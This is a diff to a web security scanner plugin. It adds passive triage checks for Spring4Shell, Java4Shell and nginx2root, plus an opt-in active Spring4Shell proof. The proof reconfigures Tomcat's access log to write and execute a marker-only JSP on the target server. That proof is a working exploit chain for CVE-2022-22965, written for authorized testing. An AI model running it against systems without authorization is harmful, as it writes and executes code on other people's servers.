@@ -944,10 +944,11 @@ async function apiStartActiveScan(_sdk, requestIDs, scanSelection) {
   if (!scanSelection || typeof scanSelection !== "object" || !Array.isArray(scanSelection.checkIDs)) {
     throw new Error("Explicit scan selection required");
   }
-  const { checkIDs, crawl, directoryBruteforce, loginSqlProbes } = scanSelection;
+  const { checkIDs, crawl, directoryBruteforce, loginSqlProbes, spring4ShellWriteProbe = false } = scanSelection;
   if (![crawl, directoryBruteforce, loginSqlProbes].every((flag) => typeof flag === "boolean")) {
     throw new Error("Scan selection flags must be explicit booleans");
   }
+  if (typeof spring4ShellWriteProbe !== "boolean") throw new Error("JSP write opt-in must be a boolean");
   if (!checkIDs.every((id) => typeof id === "string" && id.length > 0)) {
     throw new Error("Scan selection contains an invalid check ID");
   }
@@ -959,6 +960,9 @@ async function apiStartActiveScan(_sdk, requestIDs, scanSelection) {
   if (selectedIDs.size === 0) throw new Error("Select at least one check or discovery action");
   if (loginSqlProbes && !selectedIDs.has("form-link-attack")) {
     throw new Error("Login SQL probes require the Form Link Attack check");
+  }
+  if (selectedIDs.has("spring4shell-jsp-proof") !== spring4ShellWriteProbe) {
+    throw new Error("Spring4Shell JSP proof requires both its check and the per-scan JSP write opt-in");
   }
   if (userConfig.scanMode === "passive") {
     throw new Error("Passive profile selected; active scan is disabled");
@@ -994,6 +998,7 @@ async function apiStartActiveScan(_sdk, requestIDs, scanSelection) {
     allowCrawling: crawl,
     allowDirectoryBruteforce: directoryBruteforce,
     allowLoginSqlProbes: loginSqlProbes,
+    allowSpring4ShellWriteProbe: spring4ShellWriteProbe,
     concurrentRequests: userConfig.defaults.concurrentRequests,
     concurrentTargets: userConfig.defaults.concurrentTargets,
     requestsDelayMs: userConfig.defaults.requestsDelayMs,
@@ -6054,6 +6059,233 @@ var serialized_data_marker_default = defineCheck(({ step }) => {
   };
 });
 
+// CVE-2022-22965 affects Spring data binding of query/form fields, not JSON
+// @RequestBody. A matching field is an attempt/candidate, never proof of RCE.
+function spring4ShellObservedFields(request) {
+  const fields = [];
+  const add = (name, source) => {
+    let normalized = String(name).toLowerCase();
+    try { normalized = decodeURIComponent(normalized); } catch { /* Keep the already decoded form. */ }
+    if (/^class\.module\.classloader(?:\.|$)/.test(normalized)) {
+      fields.push({ source, valve: /^class\.module\.classloader\.resources\.context\.parent\.pipeline\.first\.(?:pattern|suffix|directory|prefix|filedateformat)$/.test(normalized) });
+    }
+  };
+  for (const name of new URLSearchParams((request.getQuery?.() ?? "").replace(/^\?/, "")).keys()) add(name, "query");
+  const contentType = (request.getHeader?.("content-type") ?? []).join(";").toLowerCase();
+  const body = (request.getBody?.()?.toText?.() ?? "").slice(0, 65536);
+  if (contentType.includes("application/x-www-form-urlencoded")) {
+    for (const name of new URLSearchParams(body).keys()) add(name, "form body");
+  } else if (contentType.includes("multipart/form-data")) {
+    for (const match of body.matchAll(/\bname="([^"]{1,512})"/gi)) add(match[1], "multipart form");
+  }
+  return fields;
+}
+var spring4shell_passive_default = defineCheck(({ step }) => {
+  step("inspect", (state, context) => {
+    const fields = spring4ShellObservedFields(context.target.request);
+    if (fields.length === 0) return done({ state });
+    const valve = fields.some((field) => field.valve);
+    const sources = [...new Set(fields.map((field) => field.source))].join(" and ");
+    return done({ state, findings: [{
+      name: valve ? "Spring4Shell AccessLogValve exploit path observed" : "Spring4Shell classloader binding path observed",
+      description: `CVE-2022-22965 candidate: a ${sources} parameter reaches \`class.module.classLoader\`${valve ? " and the Tomcat AccessLogValve property chain" : ""}. This is an observed request pattern, not proof that the endpoint binds the field or that the server is vulnerable. Spring's reported exploit also requires a vulnerable framework version, JDK 9+, and a compatible WAR/container deployment. Use the separately selected JSP proof check only with authorization for a server-side file write. No parameter values are copied into this finding.`,
+      severity: Severity.INFO,
+      validationStatus: "suspected",
+      correlation: { requestID: context.target.request.getId(), locations: [] }
+    }] });
+  });
+  return {
+    metadata: {
+      id: "spring4shell-passive",
+      name: "Spring4Shell Passive Watch",
+      description: "Observes CVE-2022-22965 data-binding parameter paths in query and form traffic; candidate only, no requests sent",
+      type: "passive",
+      tags: [Tags.FRAMEWORK, Tags.RCE, Tags.INFORMATION_DISCLOSURE],
+      severities: [Severity.INFO],
+      aggressivity: { minRequests: 0, maxRequests: 0 }
+    },
+    dedupeKey: keyStrategy().withHost().withPort().withPath().build(),
+    initState: () => ({})
+  };
+});
+
+// Adapted from the Java4Shell and nginx2root fingerprint checks proposed in
+// PR #3. An HTTP fingerprint cannot reveal the JVM build/CPU or nginx patches.
+function java4ShellSurface(request) {
+  const auth = (request.getHeader?.("authorization") ?? []).join(" ");
+  if (/^Basic\s+[A-Za-z0-9+/_=-]+$/i.test(auth)) return "HTTP Basic credentials";
+  const inspect = (encoded) => {
+    for (const [name, value] of new URLSearchParams(encoded)) {
+      if (/^(?:SAMLRequest|SAMLResponse|assertion|base64(?:data|input)?|encoded(?:data|input)?)$/i.test(name) && /^[A-Za-z0-9+/_=-]{8,}$/.test(value)) {
+        return `parameter ${name}`;
+      }
+    }
+    return "";
+  };
+  const query = inspect(request.getQuery?.() ?? "");
+  if (query) return query;
+  const type = (request.getHeader?.("content-type") ?? []).join(" ");
+  if (/application\/x-www-form-urlencoded/i.test(type)) {
+    return inspect((request.getBody?.()?.toText?.() ?? "").slice(0, 65536));
+  }
+  return "";
+}
+function java4ShellStackSignal(request, response) {
+  const server = (response?.getHeader?.("server") ?? []).join(" ");
+  const powered = (response?.getHeader?.("x-powered-by") ?? []).join(" ");
+  const product = (response?.getHeader?.("x-jenkins") ?? []).join(" ");
+  const cookie = (request.getHeader?.("cookie") ?? []).join(" ");
+  const setCookie = (response?.getHeader?.("set-cookie") ?? []).join(" ");
+  if (product || /apache-coyote|tomcat|jetty|wildfly|jboss|undertow/i.test(`${server} ${powered}`)) return "Java application server header";
+  if (/\bJSESSIONID\s*=/i.test(`${cookie} ${setCookie}`)) return "JSESSIONID cookie";
+  if (/\.(?:jsp|jsf|faces)(?:$|[/?])/i.test(request.getPath?.() ?? "")) return "Java servlet path";
+  return "";
+}
+var java4shell_detection_default = defineCheck(({ step }) => {
+  step("inspect", (state, context) => {
+    const request = context.target.request;
+    const surface = java4ShellSurface(request);
+    const stack = java4ShellStackSignal(request, context.target.response);
+    if (!surface || !stack) return done({ state });
+    return done({ state, findings: [{
+      name: "Java4Shell (CVE-2026-114938) exposure to assess",
+      description: `The intercepted request includes ${surface}, and ${stack} suggests a Java application. This is only a triage signal for CVE-2026-114938; the plugin did not send a malformed Base64 payload. HTTP cannot establish the exact OpenJDK build, CPU AVX-512 VBMI support, Base64 decoder path, or mitigation flags. Verify locally with the runtime vendor's advisory, Java build and CPU features. No credential or parameter value is stored in this finding.`,
+      severity: Severity.INFO,
+      validationStatus: "suspected",
+      correlation: { requestID: request.getId(), locations: [] }
+    }] });
+  });
+  return {
+    metadata: {
+      id: "java4shell-detection",
+      name: "Java4Shell (CVE-2026-114938) Passive Triage",
+      description: "Correlates a Java fingerprint with a Base64 input surface; information only, no overflow trigger",
+      type: "passive",
+      tags: [Tags.RCE, Tags.INFRASTRUCTURE, Tags.INFORMATION_DISCLOSURE],
+      severities: [Severity.INFO],
+      aggressivity: { minRequests: 0, maxRequests: 0 }
+    },
+    dedupeKey: keyStrategy().withHost().withPort().build(),
+    initState: () => ({})
+  };
+});
+
+function compareNginxVersions(left, right) {
+  const a = left.split(".").map(Number);
+  const b = right.split(".").map(Number);
+  for (let i = 0; i < 3; i += 1) {
+    if (a[i] !== b[i]) return a[i] - b[i];
+  }
+  return 0;
+}
+var nginx2root_detection_default = defineCheck(({ step }) => {
+  step("inspect", (state, context) => {
+    const server = (context.target.response?.getHeader?.("server") ?? []).join(" ");
+    const match = /\bnginx\/(\d+\.\d+\.\d+)\b/i.exec(server);
+    if (!match) return done({ state });
+    const version = match[1];
+    if (compareNginxVersions(version, "1.9.5") < 0 || compareNginxVersions(version, "1.31.9") >= 0 || /^1\.30\./.test(version) && compareNginxVersions(version, "1.30.7") >= 0) return done({ state });
+    return done({ state, findings: [{
+      name: `nginx2root (CVE-2026-123007) banner candidate`,
+      description: `The Server header advertises nginx/${version}, within the upstream range for CVE-2026-123007. This is a banner-only possibility. Distribution backports, the actual binary, HTTP/2 configuration and exploitability are unknown; confirm on the host against the vendor advisory. No memory-corruption payload is sent.`,
+      severity: Severity.INFO,
+      validationStatus: "suspected",
+      correlation: { requestID: context.target.request.getId(), locations: [] }
+    }] });
+  });
+  return {
+    metadata: {
+      id: "nginx2root-detection",
+      name: "nginx2root (CVE-2026-123007) Passive Triage",
+      description: "Flags affected upstream nginx banner ranges; information only, no memory-corruption trigger",
+      type: "passive",
+      tags: [Tags.RCE, Tags.INFRASTRUCTURE, Tags.INFORMATION_DISCLOSURE],
+      severities: [Severity.INFO],
+      aggressivity: { minRequests: 0, maxRequests: 0 }
+    },
+    dedupeKey: keyStrategy().withHost().withPort().build(),
+    initState: () => ({})
+  };
+});
+
+const SPRING4SHELL_VALVE = "class.module.classLoader.resources.context.parent.pipeline.first.";
+function spring4ShellFormSpec(request, fields) {
+  const spec = request.toSpec();
+  spec.setMethod("POST");
+  spec.setHeader("Content-Type", "application/x-www-form-urlencoded");
+  spec.setBody(new URLSearchParams(Object.entries(fields).map(([name, value]) => [SPRING4SHELL_VALVE + name, value])).toString());
+  return spec;
+}
+var spring4shell_jsp_proof_default = defineCheck(({ step }) => {
+  step("prove", async (state, context) => {
+    if (context.config?.allowSpring4ShellWriteProbe !== true) return done({ state });
+    const source = context.target.request;
+    const nonce = createPrefixedRandomId("").replace(/[^a-z0-9]/g, "");
+    const filename = `offensia-s4s-${nonce}.jsp`;
+    const marker = `OFFENSIA_S4S_PROOF:${nonce}`;
+    const jspPath = `/${filename}`;
+    const getSpec = (path) => {
+      const spec = source.toSpec();
+      spec.setMethod("GET");
+      spec.setPath(path);
+      spec.setQuery("");
+      spec.setBody("");
+      return spec;
+    };
+    // Never overwrite an existing resource, including a soft-404 returning 200.
+    const preflight = await context.sdk.requests.send(getSpec(jspPath));
+    if (preflight.response?.getCode() !== 404) return done({ state });
+    let changed = false;
+    try {
+      const pattern = `%{X-OffensIA-J4S-Open}i out.print("${marker}"); new java.io.File(application.getRealPath(request.getServletPath())).delete(); %{X-OffensIA-J4S-Close}i`;
+      changed = true;
+      await context.sdk.requests.send(spring4ShellFormSpec(source, {
+        pattern, suffix: ".jsp", directory: "webapps/ROOT", prefix: filename.slice(0, -4), fileDateFormat: ""
+      }));
+      const trigger = getSpec(source.getPath());
+      trigger.setHeader("X-OffensIA-J4S-Open", "<%");
+      trigger.setHeader("X-OffensIA-J4S-Close", "%>//");
+      await context.sdk.requests.send(trigger);
+    } finally {
+      if (changed) {
+        // The remote original values cannot be read through this vulnerability.
+        // Restore Tomcat's usual access-log settings on a best-effort basis.
+        await context.sdk.requests.send(spring4ShellFormSpec(source, {
+          pattern: "common", suffix: ".txt", directory: "logs", prefix: "localhost_access_log", fileDateFormat: ".yyyy-MM-dd"
+        }));
+      }
+    }
+    for (let attempt = 0; attempt < 2; attempt++) {
+      if (attempt) await new Promise((resolve) => setTimeout(resolve, 1e3));
+      const verified = await context.sdk.requests.send(getSpec(jspPath));
+      const text = verified.response?.getBody?.()?.toText?.() ?? "";
+      if (verified.response?.getCode() === 200 && text.includes(marker)) {
+        return done({ state, findings: [{
+          name: "Spring4Shell (CVE-2022-22965) JSP execution confirmed",
+          description: `A unique marker was written through Tomcat AccessLogValve and returned by \`${jspPath}\` as an executed JSP. The JSP contains only a fixed marker print and a self-delete attempt; it accepts no commands. This proves the reported server-side file-write and JSP execution path. The check attempted to restore common Tomcat access-log settings, but cannot recover a custom original configuration. Verify log configuration and remove \`${jspPath}\` manually if it remains.`,
+          severity: Severity.CRITICAL,
+          validationStatus: "confirmed",
+          correlation: { requestID: verified.request.getId(), locations: [] }
+        }] });
+      }
+    }
+    return done({ state });
+  });
+  return {
+    metadata: {
+      id: "spring4shell-jsp-proof",
+      name: "Spring4Shell JSP Proof (writes server file)",
+      description: "Explicit opt-in only: changes Tomcat access-log settings, writes a marker-only JSP, checks execution, then attempts restore and self-delete",
+      type: "active",
+      tags: [Tags.FRAMEWORK, Tags.RCE],
+      severities: [Severity.CRITICAL],
+      aggressivity: { minRequests: 5, maxRequests: 6 }
+    },
+    dedupeKey: keyStrategy().withHost().withPort().withPath().build(),
+    initState: () => ({})
+  };
+});
+
 // packages/backend/src/checks/java-deser-watch/index.ts
 var RICHFACES = /\/faces\/a4j_[0-9.]+\//i;
 var JSF_FIELD = /\b(jsf_tree_64|jsf_state_64|javax\.faces\.ViewState)\b/i;
@@ -10212,6 +10444,10 @@ var checks = [
   sensitive_data_in_url_default,
   sensitive_discoverer_default,
   serialized_data_marker_default,
+  spring4shell_passive_default,
+  java4shell_detection_default,
+  nginx2root_detection_default,
+  spring4shell_jsp_proof_default,
   java_deser_watch_default,
   sqli_boolean_blind_default,
   ssi_injection_default,
